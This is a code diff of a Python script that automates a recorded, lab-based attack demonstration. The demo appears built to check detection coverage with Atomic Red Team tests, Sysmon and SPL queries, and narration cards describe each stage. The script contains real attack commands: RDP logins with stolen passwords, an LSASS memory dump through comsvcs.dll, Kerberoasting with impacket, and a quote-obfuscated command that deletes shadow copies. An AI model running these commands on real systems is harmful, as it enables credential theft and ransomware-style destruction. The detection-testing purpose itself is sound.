@@ -18,6 +18,8 @@ EXPORT = "python3 /opt/rasd/tools/lab/demo/export-window.py"
 INBOX = "/var/lib/rasd-demo/inbox"
 GITHUB = "github.com/engziyad/RASD/commits/assurance-model"
 SHADOW_SPL = "/opt/rasd/queries/shadows/spl/T1490_shadow_copy_deletion.quote_inside_recovery_words.spl"
+CLOSE_RDP = "for i in 1 2 3 4; do wmctrl -c FreeRDP || break; sleep 1; done"
+ONE_SHELL = "Get-Process powershell | ? Id -ne $PID | Stop-Process -Force; Set-Location C:\\; cls"
 QUOTED = "cmd /c 'vssadmin del\"\"ete sha\"dows\" /for=C: /oldest /quiet'"
 
 
@@ -71,7 +73,7 @@ def rdp(lines, hold=3.5, settle=0.8):
 
 def connect_rdp():
     """Open a fresh Remote Desktop to the file server as the stolen account (off camera)."""
-    return hidden([{"do": "sh", "cmd": "wmctrl -c FreeRDP"}, {"do": "wait", "s": 3},
+    return hidden([{"do": "sh", "cmd": CLOSE_RDP}, {"do": "wait", "s": 6},
                    {"do": "focus", "win": KALI, "where": "body"}, {"do": "key", "keys": "ctrl+l"},
                    {"do": "type", "text": "xfreerdp /v:192.168.56.132 /u:itadmin /p:\"$(cat ~/.loot/fs01)\" /cert:ignore /size:1600x840 >/dev/null 2>&1 &"},
                    {"do": "key", "keys": "Return"}, {"do": "wait", "s": 55}]) + [{"do": "rdp_shell"}]
@@ -126,7 +128,8 @@ def s00_prep():
         {"do": "type", "text": "xfreerdp /v:192.168.56.132 /u:itadmin /p:\"$(cat ~/.loot/fs01)\" /cert:ignore /size:1600x840 >/dev/null 2>&1 &"},
         {"do": "key", "keys": "Return"}, {"do": "wait", "s": 75},
         {"do": "rdp_shell"},
-        *rdp(["vssadmin create shadow /for=C:", "Remove-Item $env:TEMP\\Invoke-AtomicTest-ExecutionLog.csv -EA 0; cls"], hold=10),
+        *rdp([ONE_SHELL, "Remove-Item C:\\*.akira, C:\\Temp\\p.cab, $env:USERPROFILE\\Desktop\\akira_readme.txt, $env:TEMP\\Invoke-AtomicTest-ExecutionLog.csv -EA 0",
+              "schtasks /Delete /TN spawn /F *> $null; vssadmin create shadow /for=C:; cls"], hold=10),
     ]
 
 
@@ -153,17 +156,17 @@ def s01_seal():
 
 def s02_entry():
     b = clear(KALI)
-    b += red("The way in", "He holds stolen credentials. First he looks for the door they open.")
+    b += red("The way in", "Two stolen passwords: one server's administrator, one employee. First, which door is open?")
     b += kali("nmap -Pn -n --open -p 88,135,389,445,3389 192.168.56.129 192.168.56.132", hold=7, must="3389/tcp")
     b += red("The way in", "No exploit, no noise. He signs in to the file server as its own administrator.")
-    b += hidden([{"do": "sh", "cmd": "wmctrl -c FreeRDP"}, {"do": "wait", "s": 4}]) + clear(KALI)
+    b += hidden([{"do": "sh", "cmd": CLOSE_RDP}, {"do": "wait", "s": 6}]) + clear(KALI)
     b += [{"do": "type", "text": "xfreerdp /v:192.168.56.132 /u:itadmin /p:\"$(cat ~/.loot/fs01)\" /cert:ignore /size:1600x840 >/dev/null 2>&1 &"},
           {"do": "key", "keys": "Return"}, {"do": "wait", "s": 55}]
     b += [{"do": "rdp_shell"}]
-    b += red("Where am I?", "The domain answers any member. Who works here, and who holds the keys?")
+    b += red("Where am I?", "Administrator of this server. He asks the domain who works here.")
     b += rdp(["cls", "whoami"], hold=2.5) + atomic("T1087.002-1", hold=11)
     b += sysmon("\"net user /domain\"", 120)
-    b += red("Where is the crown?", "One more polite question: which machine runs the domain?")
+    b += red("Access is denied", "King of one machine, a stranger to the domain. He asks once more: who runs it?", status="BLOCKED")
     b += rdp(["cls"], hold=1) + atomic("T1018-21", hold=11)
     b += sysmon("\"net group /domain\" \"Domain controllers\"", 120)
     b += wait(5)
@@ -171,7 +174,7 @@ def s02_entry():
 
 
 def s03_memory():
-    b = red("The fast way", "Every password in use sits in one process: LSASS. He reaches straight for its memory.")
+    b = red("The fast way", "He needs a name the domain knows. Names are kept in one process: LSASS.")
     b += rdp(["cls", "$p=(Get-Process lsass).Id",
               "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump $p C:\\Windows\\Temp\\lsass.dmp full"], hold=6)
     b += red("The door is guarded", "The antivirus cut him off at the word. A careful man does not push a guarded door twice.", status="BLOCKED")
@@ -189,7 +192,7 @@ SPNS = ["MSSQLSvc/sqlrpt01.lab.local:1433", "MSSQLSvc/sql01.lab.local:1433",
 
 def s04_bait():
     b = clear(KALI)
-    b += red("The quiet way", "He stops touching the host and asks the domain, over the wire, for a ticket of his own.")
+    b += red("The quiet way", "The second password is an employee's. The domain answers its people, even from outside.")
     b += kali("cd ~/op && impacket-getTGT \"lab.local/n.salem:$(cat ~/.loot/lab)\" -dc-ip 192.168.56.129 2>&1 | tail -2", hold=6, must="Saving ticket")
     b += red("A ticket for every service", "One roastable ticket per service account, each crackable offline at home.")
     b += kali("export KRB5CCNAME=~/op/n.salem.ccache; for s in " + " ".join(SPNS) +
@@ -331,9 +334,9 @@ def s12_decide():
 
 CARDS = {
     "s01-seal": ("1", "The seal", "def", "Before any attack he writes down what will be caught and what will be missed, and seals it."),
-    "s02-entry": ("2", "The key", "atk", "He does not break in. A stolen administrator password is enough."),
+    "s02-entry": ("2", "The key", "atk", "He does not break in. A stolen administrator password opens the door."),
     "s03-memory": ("3", "The guarded door", "atk", "The fast way to every password in the building, if nobody is standing there."),
-    "s04-bait": ("4", "The bait", "atk", "He stops touching the machine and asks the domain politely. It gives him everything he asks for."),
+    "s04-bait": ("4", "The bait", "atk", "He leaves the machine alone and asks the domain politely. It gives him everything he asks for."),
     "s05-hold": ("5", "The foothold", "atk", "A way back in, and a bag for what he takes."),
     "s06-dark": ("6", "Lights out", "atk", "The most dangerous minute of an intrusion makes no sound at all."),
     "s07-blow": ("7", "The blow", "atk", "Nobody is watching now."),
